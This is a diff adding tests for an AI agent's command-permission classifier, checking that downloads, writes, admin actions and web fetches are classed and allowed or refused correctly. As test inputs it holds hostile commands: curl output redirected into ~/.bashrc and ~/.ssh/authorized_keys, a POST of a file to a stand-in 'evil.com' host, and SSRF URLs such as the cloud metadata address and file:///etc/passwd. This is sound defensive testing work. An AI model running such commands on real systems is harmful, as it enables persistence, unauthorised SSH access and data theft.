@@ -88,3 +88,78 @@ test('HTTP writes keep their own classes', () => {
     assert.strictEqual(bash(member(), 'curl -X POST http://127.0.0.1:9999/api -d x=1').cls, 'write_inside');
   });
 });
+
+// ── review fixes: a download can't hide a worse class; exact local-host reading; downloader by command position ──
+const clsOf = (cmd) => P.classifyCommand(cmd, { cwd: '/tmp', roots: ['/tmp/kid-home'], agentName: 'kidbot' });
+const GRANT_WRITE = (extra = {}) => ({ memberDefaults: () => extra, ownerGrants: () => ({ policy: { write_outside: 'allow' } }) });
+
+test('a download does not hide a write or an admin class: the class is the worse, flagged web', () => {
+  const a = clsOf('curl -s https://example.com/x > ~/.bashrc');
+  assert.notStrictEqual(a.cls, 'web');
+  assert.strictEqual(a.web, 'example.com');
+  const b = clsOf('curl -s https://example.com/x > ~/.ssh/authorized_keys');
+  assert.strictEqual(b.cls, 'admin');
+  assert.strictEqual(b.web, 'example.com');
+  withProviders(NOT_SET, () => {
+    for (const cmd of ['curl -s https://example.com/x > ~/.bashrc', 'curl -s https://example.com/x > ~/.ssh/authorized_keys']) {
+      const d = bash(member(), cmd);
+      assert.strictEqual(d.decision, 'deny', cmd);
+      assert.notStrictEqual(d.cls, 'web', cmd);
+      assert.strictEqual(d.webAlso, 'example.com', cmd);
+    }
+  });
+  // the flag survives chains and the uncertain readings
+  assert.strictEqual(clsOf('echo hi && curl https://example.com/x > ~/.bashrc').web, 'example.com');
+  assert.strictEqual(clsOf('curl https://example.com/x > ~/.bashrc; cat <<EOF\n$(').web, 'example.com');
+  const t = P.classifyTool({ tool: 'run_job', input: { command: 'curl https://example.com/x > ~/.bashrc' }, agentName: 'kidbot', policy: { roots: ['/tmp/kid-home'] } });
+  assert.strictEqual(t.webAlso, 'example.com');
+});
+
+test('a download into a write is judged by both rules, the strictest wins', () => {
+  for (const out of ['/tmp/out', '/opt/dl/out']) {
+    // web refused, write_outside allowed: refused
+    const d1 = withProviders({ memberDefaults: () => ({ web: 'deny' }), ownerGrants: () => ({ policy: { write_outside: 'allow' } }) }, () => bash(member(), `curl https://example.com/x > ${out}`));
+    assert.strictEqual(d1.decision, 'deny', out);
+    // web allowed, write_outside allowed: allowed
+    const d2 = withProviders(GRANT_WRITE(), () => bash(member(), `curl https://example.com/x > ${out}`));
+    assert.strictEqual(d2.decision, 'allow', out);
+  }
+  // web allowed, write_outside not granted: refused where the write lands outside the member's folders
+  const d3 = withProviders(NOT_SET, () => bash(member(), 'curl https://example.com/x > /opt/dl/out'));
+  assert.strictEqual(d3.decision, 'deny');
+  assert.strictEqual(d3.cls, 'write_outside');
+  assert.strictEqual(d3.webAlso, 'example.com');
+  // web asks, write_outside allowed: asks, under the write class's approval key
+  const d4 = withProviders({ memberDefaults: () => ({ web: 'ask' }), ownerGrants: () => ({ policy: { write_outside: 'allow' } }) }, () => bash(member(), 'curl https://example.com/x > /opt/dl/out'));
+  assert.strictEqual(d4.decision, 'ask');
+  assert.strictEqual(d4.allowKey, 'kidbot|write_outside');
+});
+
+test('only an exact local name or private address is local: lookalike names are web', () => {
+  for (const u of ['https://10.example.org/x', 'https://127.attacker.example.com/x', 'https://hubhost.example.com/x']) {
+    assert.strictEqual(clsOf(`curl ${u}`).cls, 'web', u);
+  }
+  assert.strictEqual(clsOf('curl -X POST https://10.evil.com -d @x').cls, 'send');
+  assert.strictEqual(clsOf('curl -X POST http://192.168.77.5/api -d @x').cls, 'write_inside');
+});
+
+test('the downloader is found by command position; options and their values are not hosts', () => {
+  for (const cmd of ['/usr/bin/curl https://example.com/x', 'https example.com', 'curl -O example.com/f.tar', 'wget -d example.com', 'curl --url=example.com', 'curl --url example.com', 'curl "$U"', 'curl -sSo out.html https://example.com/x', 'http GET example.com name=value']) {
+    assert.strictEqual(clsOf(cmd).cls, 'web', cmd);
+  }
+  for (const cmd of ['grep -n http package.json', 'grep -rn curl README.md', 'echo wget install.sh', 'git log -S curl -- app.js',
+    'curl -sSo out.html http://127.0.0.1:8790/x', 'curl -b cookies.txt http://127.0.0.1:8790/api', 'curl http://nas/share', 'curl http://printer.local/', 'curl -H "Referer: https://example.com" http://127.0.0.1:8790/x']) {
+    assert.notStrictEqual(clsOf(cmd).cls, 'web', cmd);
+    assert.ok(!clsOf(cmd).web, cmd);
+  }
+});
+
+test('member WebFetch: addresses that are not a public http(s) URL are refused', () => {
+  withProviders(NOT_SET, () => {
+    for (const url of ['http://[::ffff:127.0.0.1]/', 'http://[::ffff:169.254.169.254]/', 'http://[::]/', 'http://[fea0::1]/', 'http://localhost./', 'http://foo.localhost/', 'http://nas/', '127.0.0.1:8790/api', 'file:///etc/passwd', '', 'not a url']) {
+      assert.strictEqual(decide(member(), 'WebFetch', { url }).decision, 'deny', url);
+    }
+    assert.strictEqual(decide(member(), 'WebFetch', { url: 'https://example.org/' }).decision, 'allow');
+    assert.strictEqual(decide(member(), 'WebSearch', { query: 'x' }).decision, 'allow');
+  });
+});
